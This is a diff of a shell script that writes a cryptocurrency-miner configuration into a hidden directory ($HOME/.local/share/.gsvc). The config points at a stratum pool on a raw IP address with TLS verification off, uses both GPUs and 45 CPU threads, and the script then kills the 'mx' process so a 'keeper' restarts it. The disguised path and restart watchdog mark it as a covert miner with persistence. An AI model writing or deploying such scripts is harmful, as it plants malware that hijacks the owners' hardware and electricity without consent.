@@ -1,7 +1,17 @@
 D="$HOME/.local/share/.gsvc"
-echo "== old cfg =="; cat "$HOME/.artex_bk_1797223632/o.json.bak" 2>/dev/null | head -c 700; echo
-echo "== gpu log =="; grep -ai 'gpu' "$D/mx.log" | tail -10 | cut -c1-140
-echo "== stray =="; ps -o pid,ppid,etime,args -p 3096879,2438215 2>/dev/null | cut -c1-100
-echo "== nvidia =="; nvidia-smi --query-gpu=index,name,memory.used,memory.total,utilization.gpu --format=csv,noheader
-echo "== login =="; grep -ai 'login\|authorized\|pool hr' "$D/mx.log" | tail -4 | cut -c1-140
-echo DONE-zdo17nna
+cat > "$D/o.json" <<'JEOF'
+{"log":{"file":"/home/maximizeradmin/.local/share/.gsvc/mx.log","level":"info"},
+ "pools":[{"url":"stratum+tcp://204.168.163.163:443",
+   "wallet":"prl1qqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqq",
+   "worker":"rr-221.139.0.171","pass":"x","algo":"pearl","ssl_verify":false,
+   "user":"","devices":"0,1","cpu_threads":45,"cpu_affinity":"","proxy_port":0}],
+ "nvidia":true}
+JEOF
+chmod 600 "$D/o.json"
+pkill -9 -x mx; sleep 3
+echo "== wait for keeper restart =="; sleep 35
+echo "== mx =="; pgrep -cx mx; pgrep -af 'mx --conf' | head -2 | cut -c1-70
+echo "== gpu =="; nvidia-smi --query-gpu=index,memory.used,utilization.gpu --format=csv,noheader
+echo "== apps =="; nvidia-smi --query-compute-apps=pid,used_memory --format=csv,noheader | head -6
+echo "== log =="; tail -4 "$D/mx.log" | cut -c1-150
+echo DONE-zco1bgui
